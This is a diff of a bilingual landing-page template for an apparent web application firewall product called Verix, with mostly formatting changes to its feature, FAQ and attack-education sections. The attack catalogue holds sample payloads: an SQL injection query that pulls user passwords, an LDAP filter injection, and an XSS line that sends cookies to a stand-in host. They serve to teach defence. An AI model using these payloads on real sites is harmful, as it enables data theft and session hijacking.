             <h3 style="font-size:24px;font-weight:700;margin-top:16px;line-height:1.25;">
-              {{ tr('Inspeksi Terpadu dari Lapisan Jaringan hingga Payload HTTP', 'Unified Inspection from Network Layer to HTTP Payloads') }}
+              {{ tr('Inspeksi Terpadu dari Lapisan Jaringan hingga Payload HTTP', 'Unified Inspection from Network Layer
+              to HTTP Payloads') }}
             </h3>
           </div>
-          <div style="background:rgba(6,17,14,0.72);border:1px solid rgba(52,211,153,0.28);border-radius:14px;padding:16px;backdrop-filter:blur(10px);">
+          <div
+            style="background:rgba(6,17,14,0.72);border:1px solid rgba(52,211,153,0.28);border-radius:14px;padding:16px;backdrop-filter:blur(10px);">
             <div class="mono" style="font-size:11.5px;color:#34D399;margin-bottom:6px;">PIPELINE OVERVIEW</div>
             <div style="font-size:13px;color:#D1FAE5;line-height:1.55;">
-              Client → <strong>Verix WAF Gateway (L1 Rate Limit + L2 XGBoost)</strong> → Allow / Block (403/429) → Live SOC &amp; Telegram Bot
+              Client → <strong>Verix WAF Gateway (L1 Rate Limit + L2 XGBoost)</strong> → Allow / Block (403/429) → Live
+              SOC &amp; Telegram Bot
             </div>
           </div>
         </div>
@@ -938,31 +1141,48 @@
         <div class="cap-list">
           <div class="cap-row">
             <div class="cap-ico">
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
+              </svg>
             </div>
             <div>
               <h3>{{ tr('Multi-Tier Pure XGBoost Engine', 'Multi-Tier Pure XGBoost Engine') }}</h3>
-              <p>{{ tr('Menggabungkan klasifikasi flow jaringan berbasis CIC-IDS2017 (DDoS, DoS Slowloris, PortScan, Brute Force) dan detektor payload HTTP TF-IDF XGBoost (SQLi, XSS, LDAP/XPath).', 'Combines CIC-IDS2017 network flow classification (DDoS, DoS Slowloris, PortScan, Brute Force) with TF-IDF XGBoost HTTP payload detection (SQLi, XSS, LDAP/XPath).') }}</p>
+              <p>{{ tr('Menggabungkan klasifikasi flow jaringan berbasis CIC-IDS2017 (DDoS, DoS Slowloris, PortScan,
+                Brute Force) dan detektor payload HTTP TF-IDF XGBoost (SQLi, XSS, LDAP/XPath).', 'Combines CIC-IDS2017
+                network flow classification (DDoS, DoS Slowloris, PortScan, Brute Force) with TF-IDF XGBoost HTTP
+                payload detection (SQLi, XSS, LDAP/XPath).') }}</p>
             </div>
           </div>
 
           <div class="cap-row">
             <div class="cap-ico">
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 6v6l4 2"/></svg>
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <circle cx="12" cy="12" r="10" />
+                <path d="M12 6v6l4 2" />
+              </svg>
             </div>
             <div>
-              <h3>{{ tr('Integrasi Fleksibel: Reverse Proxy & PHP Agent', 'Flexible Integration: Reverse Proxy & PHP Agent') }}</h3>
-              <p>{{ tr('Lindungi aplikasi web tanpa mengubah kode melalui Reverse Proxy WAF Gateway, atau tanamkan PHP Security Agent ringan dengan header inspeksi langsung.', 'Protect web apps with zero code changes via the Reverse Proxy WAF Gateway, or embed our lightweight PHP Security Agent for direct request inspection.') }}</p>
+              <h3>{{ tr('Integrasi Fleksibel: Reverse Proxy & PHP Agent', 'Flexible Integration: Reverse Proxy & PHP
+                Agent') }}</h3>
+              <p>{{ tr('Lindungi aplikasi web tanpa mengubah kode melalui Reverse Proxy WAF Gateway, atau tanamkan PHP
+                Security Agent ringan dengan header inspeksi langsung.', 'Protect web apps with zero code changes via
+                the Reverse Proxy WAF Gateway, or embed our lightweight PHP Security Agent for direct request
+                inspection.') }}</p>
             </div>
           </div>
 
           <div class="cap-row">
             <div class="cap-ico">
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z" />
+              </svg>
             </div>
             <div>
-              <h3>{{ tr('AI Security Copilot & Mitigasi 1-Klik Telegram', 'AI Security Copilot & 1-Click Telegram Mitigation') }}</h3>
-              <p>{{ tr('Dapatkan analisis insiden kontekstual dan rekomendasi patch secara instan dari AI Copilot, serta tombol tindakan cepat langsung di bot Telegram.', 'Receive contextual incident breakdowns and instant remediation guidance from AI Copilot, paired with quick-action buttons directly in Telegram.') }}</p>
+              <h3>{{ tr('AI Security Copilot & Mitigasi 1-Klik Telegram', 'AI Security Copilot & 1-Click Telegram
+                Mitigation') }}</h3>
+              <p>{{ tr('Dapatkan analisis insiden kontekstual dan rekomendasi patch secara instan dari AI Copilot, serta
+                tombol tindakan cepat langsung di bot Telegram.', 'Receive contextual incident breakdowns and instant
+                remediation guidance from AI Copilot, paired with quick-action buttons directly in Telegram.') }}</p>
             </div>
           </div>
         </div>
@@ -997,7 +1217,8 @@
         <div>
           <span class="sec-eyebrow">{{ tr('Edukasi & Kode Warna Resmi', 'Education & Official Color Taxonomy') }}</span>
           <h2 class="sec-title">
-            {{ tr('Pengertian & Standar Warna', 'Understanding & Color Standards for') }} <span>{{ tr('Serangan Siber', 'Cyber Attacks') }}</span>
+            {{ tr('Pengertian & Standar Warna', 'Understanding & Color Standards for') }} <span>{{ tr('Serangan Siber',
+              'Cyber Attacks') }}</span>
           </h2>
         </div>
         <button type="button" id="atk-next-btn" class="btn btn-outline-light">
@@ -1010,7 +1231,8 @@
       <div class="atk-stage" id="atk-stage"></div>
 
       <div class="color-legend">
-        <span style="font-weight:700;color:var(--text-muted);font-size:11.5px;text-transform:uppercase;letter-spacing:0.06em;">
+        <span
+          style="font-weight:700;color:var(--text-muted);font-size:11.5px;text-transform:uppercase;letter-spacing:0.06em;">
           {{ tr('Standar Warna Sistem:', 'System Color Standard:') }}
         </span>
         <span class="legend-chip"><i style="background:#DC2626"></i>DDoS</span>
@@ -1036,8 +1258,10 @@
           </h2>
           <p class="sec-desc" style="margin-bottom:22px;">
             {{ tr(
-              'Temukan jawaban cepat mengenai cara kerja WAF Gateway, metode integrasi, deteksi Machine Learning, hingga keamanan akun di Verix.',
-              'Find quick answers about how the WAF Gateway works, integration methods, Machine Learning detection, and account security in Verix.'
+            'Temukan jawaban cepat mengenai cara kerja WAF Gateway, metode integrasi, deteksi Machine Learning, hingga
+            keamanan akun di Verix.',
+            'Find quick answers about how the WAF Gateway works, integration methods, Machine Learning detection, and
+            account security in Verix.'
             ) }}
           </p>
           <a href="{{ url_for('contact_page') }}" class="btn btn-outline-light">
@@ -1048,78 +1272,107 @@
         <div class="faq-list">
           <details class="faq-item" open>
             <summary>
-              <span>{{ tr('Apa itu Verix dan bagaimana cara kerjanya melindungi website?', 'What is Verix and how does it protect my website?') }}</span>
+              <span>{{ tr('Apa itu Verix dan bagaimana cara kerjanya melindungi website?', 'What is Verix and how does
+                it protect my website?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Verix adalah platform Network Intrusion Detection System (NIDS) dan Web Application Firewall (WAF) berbasis Multi-Tier Pure XGBoost. Setiap permintaan HTTP masuk disaring terlebih dahulu oleh Rate Limiter (L1) dan klasifikasi payload TF-IDF XGBoost (L2) sebelum diteruskan ke server target Anda.',
-                'Verix is a Multi-Tier Pure XGBoost Network Intrusion Detection System (NIDS) and Web Application Firewall (WAF). Every incoming HTTP request is screened by the L1 Rate Limiter and L2 TF-IDF XGBoost payload classifier before reaching your origin server.'
+              'Verix adalah platform Network Intrusion Detection System (NIDS) dan Web Application Firewall (WAF)
+              berbasis Multi-Tier Pure XGBoost. Setiap permintaan HTTP masuk disaring terlebih dahulu oleh Rate Limiter
+              (L1) dan klasifikasi payload TF-IDF XGBoost (L2) sebelum diteruskan ke server target Anda.',
+              'Verix is a Multi-Tier Pure XGBoost Network Intrusion Detection System (NIDS) and Web Application Firewall
+              (WAF). Every incoming HTTP request is screened by the L1 Rate Limiter and L2 TF-IDF XGBoost payload
+              classifier before reaching your origin server.'
               ) }}
             </div>
           </details>
 
           <details class="faq-item">
             <summary>
-              <span>{{ tr('Apa perbedaan mode Reverse Proxy WAF dan PHP Security Agent?', 'What is the difference between Reverse Proxy WAF and PHP Security Agent?') }}</span>
+              <span>{{ tr('Apa perbedaan mode Reverse Proxy WAF dan PHP Security Agent?', 'What is the difference
+                between Reverse Proxy WAF and PHP Security Agent?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Mode Reverse Proxy WAF melindungi aplikasi web apa pun tanpa perlu mengubah kode sumber karena trafik dilewatkan melalui Verix Gateway. Sementara PHP Security Agent cukup ditambahkan 1 baris require di aplikasi PHP Anda untuk inspeksi langsung dengan overhead sangat rendah.',
-                'Reverse Proxy WAF mode protects any web app with zero source-code changes by routing traffic through the Verix Gateway. The PHP Security Agent requires just a single include line in your PHP app for direct low-overhead inspection.'
+              'Mode Reverse Proxy WAF melindungi aplikasi web apa pun tanpa perlu mengubah kode sumber karena trafik
+              dilewatkan melalui Verix Gateway. Sementara PHP Security Agent cukup ditambahkan 1 baris require di
+              aplikasi PHP Anda untuk inspeksi langsung dengan overhead sangat rendah.',
+              'Reverse Proxy WAF mode protects any web app with zero source-code changes by routing traffic through the
+              Verix Gateway. The PHP Security Agent requires just a single include line in your PHP app for direct
+              low-overhead inspection.'
               ) }}
             </div>
           </details>
 
           <details class="faq-item">
             <summary>
-              <span>{{ tr('Jenis serangan siber apa saja yang dapat dideteksi dan diblokir?', 'Which cyber attacks can Verix detect and block?') }}</span>
+              <span>{{ tr('Jenis serangan siber apa saja yang dapat dideteksi dan diblokir?', 'Which cyber attacks can
+                Verix detect and block?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Verix memetakan 7 kelas ancaman utama dengan kode warna konsisten: DDoS (Merah), DoS Slowloris / Hulk (Oranye), SQL Injection (Ungu), Cross-Site Scripting / XSS (Amber), LDAP & XPath Injection (Magenta), PortScan (Biru Toska), serta Brute Force (Indigo).',
-                'Verix maps 7 core threat classes with standardized colors: DDoS (Red), DoS Slowloris / Hulk (Orange), SQL Injection (Purple), Cross-Site Scripting / XSS (Amber), LDAP & XPath Injection (Magenta), PortScan (Cyan Blue), and Brute Force (Indigo).'
+              'Verix memetakan 7 kelas ancaman utama dengan kode warna konsisten: DDoS (Merah), DoS Slowloris / Hulk
+              (Oranye), SQL Injection (Ungu), Cross-Site Scripting / XSS (Amber), LDAP & XPath Injection (Magenta),
+              PortScan (Biru Toska), serta Brute Force (Indigo).',
+              'Verix maps 7 core threat classes with standardized colors: DDoS (Red), DoS Slowloris / Hulk (Orange), SQL
+              Injection (Purple), Cross-Site Scripting / XSS (Amber), LDAP & XPath Injection (Magenta), PortScan (Cyan
+              Blue), and Brute Force (Indigo).'
               ) }}
             </div>
           </details>
 
           <details class="faq-item">
             <summary>
-              <span>{{ tr('Bagaimana cara kerja AI Security Copilot dan notifikasi Telegram?', 'How do AI Security Copilot and Telegram alerts work?') }}</span>
+              <span>{{ tr('Bagaimana cara kerja AI Security Copilot dan notifikasi Telegram?', 'How do AI Security
+                Copilot and Telegram alerts work?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Saat serangan terdeteksi, Verix mengirim notifikasi instan ke akun Telegram Anda lengkap dengan tombol aksi 1-klik (tandai ditangani / false positive). Di dashboard, Anda juga bisa mengklik "Tanya AI" pada setiap insiden agar AI Copilot membedah payload dan memberikan langkah mitigasi.',
-                'When an attack occurs, Verix dispatches instant alerts to your Telegram account with 1-click action buttons (resolve / false positive). Inside the dashboard, clicking "Ask AI" on any incident lets AI Copilot inspect the payload and recommend remediation steps.'
+              'Saat serangan terdeteksi, Verix mengirim notifikasi instan ke akun Telegram Anda lengkap dengan tombol
+              aksi 1-klik (tandai ditangani / false positive). Di dashboard, Anda juga bisa mengklik "Tanya AI" pada
+              setiap insiden agar AI Copilot membedah payload dan memberikan langkah mitigasi.',
+              'When an attack occurs, Verix dispatches instant alerts to your Telegram account with 1-click action
+              buttons (resolve / false positive). Inside the dashboard, clicking "Ask AI" on any incident lets AI
+              Copilot inspect the payload and recommend remediation steps.'
               ) }}
             </div>
           </details>
 
           <details class="faq-item">
             <summary>
-              <span>{{ tr('Apakah saya bisa mendaftar dan login menggunakan akun Google?', 'Can I sign up and log in using my Google account?') }}</span>
+              <span>{{ tr('Apakah saya bisa mendaftar dan login menggunakan akun Google?', 'Can I sign up and log in
+                using my Google account?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Ya. Halaman masuk dan registrasi mendukung Login dengan Google (OAuth 2.0) serta dilengkapi proteksi Google reCAPTCHA v2 dan kebijakan kata sandi kuat (minimal 8 karakter kombinasi huruf besar, huruf kecil, angka, dan simbol).',
-                'Yes. Both sign-in and registration support Continue with Google (OAuth 2.0), protected by Google reCAPTCHA v2 and a strong password policy (at least 8 characters combining uppercase, lowercase, numbers, and symbols).'
+              'Ya. Halaman masuk dan registrasi mendukung Login dengan Google (OAuth 2.0) serta dilengkapi proteksi
+              Google reCAPTCHA v2 dan kebijakan kata sandi kuat (minimal 8 karakter kombinasi huruf besar, huruf kecil,
+              angka, dan simbol).',
+              'Yes. Both sign-in and registration support Continue with Google (OAuth 2.0), protected by Google
+              reCAPTCHA v2 and a strong password policy (at least 8 characters combining uppercase, lowercase, numbers,
+              and symbols).'
               ) }}
             </div>
           </details>
 
           <details class="faq-item">
             <summary>
-              <span>{{ tr('Apakah data monitoring website saya aman dari pengguna lain?', 'Is my website monitoring data isolated from other users?') }}</span>
+              <span>{{ tr('Apakah data monitoring website saya aman dari pengguna lain?', 'Is my website monitoring data
+                isolated from other users?') }}</span>
               <span class="faq-plus">+</span>
             </summary>
             <div class="faq-answer">
               {{ tr(
-                'Aman. Verix menerapkan isolasi multi-tenant yang ketat di setiap endpoint dashboard dan API sehingga setiap analis hanya dapat melihat alert, konfigurasi, serta riwayat milik website yang terdaftar pada akunnya sendiri.',
-                'Yes. Verix enforces strict multi-tenant ownership checks across every dashboard view and API endpoint so each analyst can only view alerts, settings, and logs belonging to their own registered websites.'
+              'Aman. Verix menerapkan isolasi multi-tenant yang ketat di setiap endpoint dashboard dan API sehingga
+              setiap analis hanya dapat melihat alert, konfigurasi, serta riwayat milik website yang terdaftar pada
+              akunnya sendiri.',
+              'Yes. Verix enforces strict multi-tenant ownership checks across every dashboard view and API endpoint so
+              each analyst can only view alerts, settings, and logs belonging to their own registered websites.'
               ) }}
             </div>
           </details>
@@ -1133,25 +1386,28 @@
     <div class="container">
       <div class="cta-banner">
         <div style="max-width:600px;">
-          <h2 class="font-display" style="font-size:clamp(26px,3.2vw,36px);font-weight:700;line-height:1.15;margin-bottom:10px;">
+          <h2 class="font-display"
+            style="font-size:clamp(26px,3.2vw,36px);font-weight:700;line-height:1.15;margin-bottom:10px;">
             {{ tr('Siap Mengamankan Website Anda dengan Verix?', 'Ready to Protect Your Websites with Verix?') }}
           </h2>
           <p style="font-size:14.5px;color:#D1FAE5;line-height:1.6;">
-            {{ tr('Daftarkan akun analis Anda, hubungkan target website melalui Reverse Proxy atau PHP Agent, dan pantau ancaman secara real-time.', 'Create your analyst account, connect your target website via Reverse Proxy or PHP Agent, and monitor threats in real time.') }}
+            {{ tr('Daftarkan akun analis Anda, hubungkan target website melalui Reverse Proxy atau PHP Agent, dan pantau
+            ancaman secara real-time.', 'Create your analyst account, connect your target website via Reverse Proxy or
+            PHP Agent, and monitor threats in real time.') }}
           </p>
         </div>
         <div style="display:flex;flex-wrap:wrap;gap:12px;">
           {% if current_user.is_authenticated %}
-            <a href="{{ url_for('index') }}" class="btn btn-white" style="padding:12px 24px;">
-              {{ tr('Masuk ke Dashboard', 'Go to Dashboard') }} →
-            </a>
+          <a href="{{ url_for('index') }}" class="btn btn-white" style="padding:12px 24px;">
+            {{ tr('Masuk ke Dashboard', 'Go to Dashboard') }} →
+          </a>
           {% else %}
-            <a href="{{ url_for('register') }}" class="btn btn-white" style="padding:12px 24px;">
-              {{ tr('Daftar Sekarang', 'Get Started Free') }} ↗
-            </a>
-            <a href="{{ url_for('login') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
-              {{ tr('Masuk Analis', 'Analyst Sign In') }}
-            </a>
+          <a href="{{ url_for('register') }}" class="btn btn-white" style="padding:12px 24px;">
+            {{ tr('Daftar Sekarang', 'Get Started Free') }} ↗
+          </a>
+          <a href="{{ url_for('login') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
+            {{ tr('Masuk Analis', 'Analyst Sign In') }}
+          </a>
           {% endif %}
         </div>
       </div>
@@ -1165,15 +1421,17 @@
         <div>
           <a href="{{ url_for('landing') }}" class="brand-lockup" style="margin-bottom:12px;">
             <svg width="32" height="32" viewBox="0 0 40 40" fill="none" xmlns="http://www.w3.org/2000/svg">
-              <rect width="40" height="40" rx="10" fill="#FFFFFF" stroke="rgba(167,243,208,0.4)" stroke-width="1.5"/>
-              <path d="M9.5 11.5H16L21.4 28H15.6L9.5 11.5Z" fill="#064E3B"/>
-              <path d="M30.5 11.5H24.4L20.2 23.7L23.1 28L30.5 11.5Z" fill="#047857"/>
-              <path d="M24.4 11.5H30.5L28.2 16.7H22.6L24.4 11.5Z" fill="#34D399"/>
+              <rect width="40" height="40" rx="10" fill="#FFFFFF" stroke="rgba(167,243,208,0.4)" stroke-width="1.5" />
+              <path d="M9.5 11.5H16L21.4 28H15.6L9.5 11.5Z" fill="#064E3B" />
+              <path d="M30.5 11.5H24.4L20.2 23.7L23.1 28L30.5 11.5Z" fill="#047857" />
+              <path d="M24.4 11.5H30.5L28.2 16.7H22.6L24.4 11.5Z" fill="#34D399" />
             </svg>
             <span><span style="color:#FFFFFF;">Veri</span><span style="color:#34D399;">x</span></span>
           </a>
           <p style="font-size:13.5px;line-height:1.65;max-width:320px;color:#9BB8AC;">
-            {{ tr('Platform Network Intrusion Detection & Web Application Firewall berbasis Multi-Tier XGBoost untuk proteksi sistem web modern.', 'Multi-Tier XGBoost Network Intrusion Detection & Web Application Firewall platform for modern web defense.') }}
+            {{ tr('Platform Network Intrusion Detection & Web Application Firewall berbasis Multi-Tier XGBoost untuk
+            proteksi sistem web modern.', 'Multi-Tier XGBoost Network Intrusion Detection & Web Application Firewall
+            platform for modern web defense.') }}
           </p>
         </div>
 
@@ -1195,220 +1453,224 @@
         <div class="footer-col">
           <h4>{{ tr('Bahasa / Language', 'Language / Bahasa') }}</h4>
           <div class="lang-pill" style="margin-top:4px;">
-            <a href="{{ url_for('set_lang', lang_code='id') }}" class="{{ 'active' if lang != 'en' else '' }}">Indonesia (ID)</a>
-            <a href="{{ url_for('set_lang', lang_code='en') }}" class="{{ 'active' if lang == 'en' else '' }}">English (EN)</a>
+            <a href="{{ url_for('set_lang', lang_code='id') }}" class="{{ 'active' if lang != 'en' else '' }}">Indonesia
+              (ID)</a>
+            <a href="{{ url_for('set_lang', lang_code='en') }}" class="{{ 'active' if lang == 'en' else '' }}">English
+              (EN)</a>
           </div>
         </div>
       </div>
 
       <div class="footer-bottom">
         <span>© Verix Security Platform · Multi-Tier Pure XGBoost NIDS &amp; WAF</span>
-        <span>{{ tr('Dikembangkan untuk Keamanan Sistem Web Real-Time', 'Built for Real-Time Web Security Operations') }}</span>
+        <span>{{ tr('Dikembangkan untuk Keamanan Sistem Web Real-Time', 'Built for Real-Time Web Security Operations')
+          }}</span>
       </div>
     </div>
   </footer>
 
   <script>
-  (function() {
-    var LANG = "{{ 'en' if lang == 'en' else 'id' }}";
-    var ATTACKS = [
-      {
-        key: "ddos",
-        name: "DDoS (Distributed Denial of Service)",
-        short: "DDoS",
-        color: "#DC2626",
-        bg: "#FEF2F2",
-        border: "#FECACA",
-        layer: "Gateway L1 · Rate Limiter + XGBoost Flow",
-        response: "HTTP 429 Too Many Requests",
-        desc: LANG === "en"
-          ? "A volumetric flood of synchronized traffic from distributed sources designed to exhaust server bandwidth, worker threads, and application availability."
-          : "Banjir permintaan serentak dalam volume tinggi dari banyak sumber untuk melumpuhkan bandwidth, thread server, dan ketersediaan layanan web.",
-        sample: "GET /api/endpoint HTTP/1.1  (185 req / 10s from distributed burst)",
-        steps: LANG === "en"
-          ? ["Sliding-window rate monitor tracks per-IP request bursts in real time.", "XGBoost CIC-IDS2017 flow classifier validates volumetric anomalies.", "Gateway blocks abusive sources with HTTP 429 and alerts SOC & Telegram."]
-          : ["Pemantau sliding-window menghitung lonjakan request per IP secara real-time.", "Model XGBoost CIC-IDS2017 memverifikasi anomali flow volumetrik.", "Gateway memblokir IP sumber dengan HTTP 429 dan mengirim peringatan ke SOC & Telegram."]
-      },
-      {
-        key: "dos",
-        name: "DoS Slowloris / Hulk",
-        short: "DoS Slowloris",
-        color: "#EA580C",
-        bg: "#FFF7ED",
-        border: "#FED7AA",
-        layer: "Network L4 · CIC-IDS2017 XGBoost",
-        response: "HTTP 429 / Connection Throttle",
-        desc: LANG === "en"
-          ? "Low-and-slow or rapid single-source exhaustion attacks that hold HTTP connections open or repeatedly hit heavy endpoints until the web server stops responding."
-          : "Serangan satu sumber yang menahan koneksi HTTP tetap terbuka perlahan (Slowloris) atau menghantam endpoint berat berulang (Hulk) hingga server kehabisan slot koneksi.",
-        sample: "X-a: keep-alive-fragment  (partial headers held open > 45s)",
-        steps: LANG === "en"
-          ? ["Flow telemetry measures abnormal packet duration and idle inter-arrival times.", "L4 XGBoost differentiates Slowloris/Hulk patterns from normal browsing.", "Rate limiter drops stalled connections and records the source IP."]
-          : ["Telemetri flow mendeteksi durasi koneksi tak wajar dan jeda paket lambat.", "Model XGBoost L4 membedakan pola Slowloris/Hulk dari trafik normal.", "Rate limiter memutus koneksi menggantung dan mencatat IP sumber."]
-      },
-      {
-        key: "sqli",
-        name: "SQL Injection (SQLi)",
-        short: "SQL Injection",
-        color: "#7C3AED",
-        bg: "#F5F3FF",
-        border: "#DDD6FE",
-        layer: "Gateway L2 · TF-IDF XGBoost WAF",
-        response: "HTTP 403 Forbidden",
-        desc: LANG === "en"
-          ? "Malicious SQL fragments injected into query parameters, forms, or headers to manipulate database queries, bypass login authentication, or exfiltrate sensitive records."
-          : "Penyisipan perintah SQL berbahaya ke parameter URL, formulir, atau header untuk memanipulasi query basis data, melewati autentikasi, atau mencuri data sensitif.",
-        sample: "/login?user=admin' UNION SELECT 1,username,password FROM users--",
-        steps: LANG === "en"
-          ? ["WAF normalizes and URL-decodes incoming query strings and request bodies.", "TF-IDF XGBoost L7 model scores SQL injection probability within milliseconds.", "Request is intercepted with HTTP 403 before ever reaching the origin database."]
-          : ["WAF menormalisasi dan men-decode query string serta body permintaan masuk.", "Model TF-IDF XGBoost L7 menilai probabilitas SQL Injection dalam hitungan milidetik.", "Permintaan langsung ditolak dengan HTTP 403 sebelum menyentuh basis data asal."]
-      },
-      {
-        key: "xss",
-        name: "Cross-Site Scripting (XSS)",
-        short: "XSS",
-        color: "#D97706",
-        bg: "#FFFBEB",
-        border: "#FDE68A",
-        layer: "Gateway L2 · TF-IDF XGBoost WAF",
-        response: "HTTP 403 Forbidden",
-        desc: LANG === "en"
-          ? "Injection of malicious JavaScript payloads into web inputs that execute inside other users' browsers to hijack sessions, steal cookies, or deface views."
-          : "Penyuntikan skrip JavaScript berbahaya ke input web yang berjalan di peramban pengguna lain untuk membajak sesi, mencuri cookie, atau memanipulasi tampilan halaman.",
-        sample: "/search?q=<img src=x onerror=fetch('https://evil.example/?c='+document.cookie)>",
-        steps: LANG === "en"
-          ? ["Payload inspector scans parameters for script tags, event handlers, and encoded vectors.", "XGBoost L7 classifies reflected and stored XSS attempts with confidence scoring.", "Gateway returns HTTP 403 and logs sanitized evidence to the SOC dashboard."]
-          : ["Inspektor muatan memindai tag skrip, event handler, dan vektor tersandi.", "XGBoost L7 mengklasifikasikan percobaan XSS lengkap dengan skor keyakinan.", "Gateway mengembalikan HTTP 403 dan mencatat bukti aman di dashboard SOC."]
-      },
-      {
-        key: "ldap",
-        name: "LDAP & XPath Injection",
-        short: "LDAP & XPath",
-        color: "#DB2777",
-        bg: "#FDF2F8",
-        border: "#FBCFE8",
-        layer: "Gateway L2 · Custom L7 Classifier",
-        response: "HTTP 403 Forbidden",
-        desc: LANG === "en"
-          ? "Crafted filter expressions targeting directory services (LDAP) or XML query engines (XPath) to bypass authentication predicates or enumerate hidden directory entries."
-          : "Manipulasi ekspresi filter pada layanan direktori (LDAP) atau query XML (XPath) untuk melewati logika autentikasi maupun membaca entri direktori tersembunyi.",
-        sample: "/directory?user=*)(|(uid=*))(&(password=*",
-        steps: LANG === "en"
-          ? ["Custom L7 class inspects boolean filter operators and XML axis expressions.", "Detects malformed LDAP/XPath predicates in query strings and POST bodies.", "Intercepts the request with HTTP 403 and alerts analysts via SOC & Telegram."]
-          : ["Kelas deteksi kustom L7 memeriksa operator filter boolean dan ekspresi sumbu XML.", "Mendeteksi predikat LDAP/XPath manipulatif di query string maupun body POST.", "Memblokir permintaan dengan HTTP 403 serta meneruskan peringatan ke SOC & Telegram."]
-      },
-      {
-        key: "portscan",
-        name: "PortScan & Reconnaissance",
-        short: "PortScan",
-        color: "#0284C7",
-        bg: "#F0F9FF",
-        border: "#BAE6FD",
-        layer: "Network L4 · CIC-IDS2017 XGBoost",
-        response: "Alert & IP Watchlist",
-        desc: LANG === "en"
-          ? "Automated probing across multiple TCP/UDP ports or hidden web routes to map running services, software versions, and potential entry points before exploitation."
-          : "Pemindaian otomatis terhadap berbagai port TCP/UDP maupun path sensitif guna memetakan layanan aktif, versi perangkat lunak, dan celah masuk sebelum eksploitasi.",
-        sample: "SYN probe sweep across ports 22, 80, 443, 3306, 5432, 8080 (< 1.2s)",
-        steps: LANG === "en"
-          ? ["Live sniffer aggregates short-lived connection probes per source host.", "L4 XGBoost identifies high-cardinality port sweep signatures.", "Logs reconnaissance alert and flags the source IP for proactive blocking."]
-          : ["Live sniffer mengumpulkan pola probe koneksi singkat per IP sumber.", "XGBoost L4 mengenali ciri pemindaian banyak port dalam jendela waktu sempit.", "Mencatat peringatan reconnaissance dan menandai IP untuk pemblokiran proaktif."]
-      },
-      {
-        key: "brute",
-        name: "Brute Force & Credential Stuffing",
-        short: "Brute Force",
-        color: "#4338CA",
-        bg: "#EEF2FF",
-        border: "#C7D2FE",
-        layer: "Self-Defense + L4 XGBoost",
-        response: "Rate Limit / Account Lockout",
-        desc: LANG === "en"
-          ? "High-frequency automated login attempts testing password dictionaries or leaked credential pairs against authentication portals and API endpoints."
-          : "Percobaan login otomatis berfrekuensi tinggi menggunakan kamus kata sandi atau daftar kredensial bocor terhadap portal autentikasi dan endpoint API.",
-        sample: "POST /login  (repeated 401 failures from single IP across 30s window)",
-        steps: LANG === "en"
-          ? ["Authentication monitor tracks consecutive failed logins per IP and email.", "Self-defense engine escalates suspicious brute-force bursts automatically.", "Throttles abusive clients and notifies administrators with source telemetry."]
-          : ["Pemantau autentikasi melacak kegagalan login beruntun per IP dan akun.", "Mesin self-defense otomatis menaikkan status saat pola brute force terdeteksi.", "Membatasi klien penyerang dan memberi notifikasi lengkap ke administrator."]
-      }
-    ];
+    (function () {
+      var LANG = "{{ 'en' if lang == 'en' else 'id' }}";
+      var ATTACKS = [
+        {
+          key: "ddos",
+          name: "DDoS (Distributed Denial of Service)",
+          short: "DDoS",
+          color: "#DC2626",
+          bg: "#FEF2F2",
+          border: "#FECACA",
+          layer: "Gateway L1 · Rate Limiter + XGBoost Flow",
+          response: "HTTP 429 Too Many Requests",
+          desc: LANG === "en"
+            ? "A volumetric flood of synchronized traffic from distributed sources designed to exhaust server bandwidth, worker threads, and application availability."
+            : "Banjir permintaan serentak dalam volume tinggi dari banyak sumber untuk melumpuhkan bandwidth, thread server, dan ketersediaan layanan web.",
+          sample: "GET /api/endpoint HTTP/1.1  (185 req / 10s from distributed burst)",
+          steps: LANG === "en"
+            ? ["Sliding-window rate monitor tracks per-IP request bursts in real time.", "XGBoost CIC-IDS2017 flow classifier validates volumetric anomalies.", "Gateway blocks abusive sources with HTTP 429 and alerts SOC & Telegram."]
+            : ["Pemantau sliding-window menghitung lonjakan request per IP secara real-time.", "Model XGBoost CIC-IDS2017 memverifikasi anomali flow volumetrik.", "Gateway memblokir IP sumber dengan HTTP 429 dan mengirim peringatan ke SOC & Telegram."]
+        },
+        {
+          key: "dos",
+          name: "DoS Slowloris / Hulk",
+          short: "DoS Slowloris",
+          color: "#EA580C",
+          bg: "#FFF7ED",
+          border: "#FED7AA",
+          layer: "Network L4 · CIC-IDS2017 XGBoost",
+          response: "HTTP 429 / Connection Throttle",
+          desc: LANG === "en"
+            ? "Low-and-slow or rapid single-source exhaustion attacks that hold HTTP connections open or repeatedly hit heavy endpoints until the web server stops responding."
+            : "Serangan satu sumber yang menahan koneksi HTTP tetap terbuka perlahan (Slowloris) atau menghantam endpoint berat berulang (Hulk) hingga server kehabisan slot koneksi.",
+          sample: "X-a: keep-alive-fragment  (partial headers held open > 45s)",
+          steps: LANG === "en"
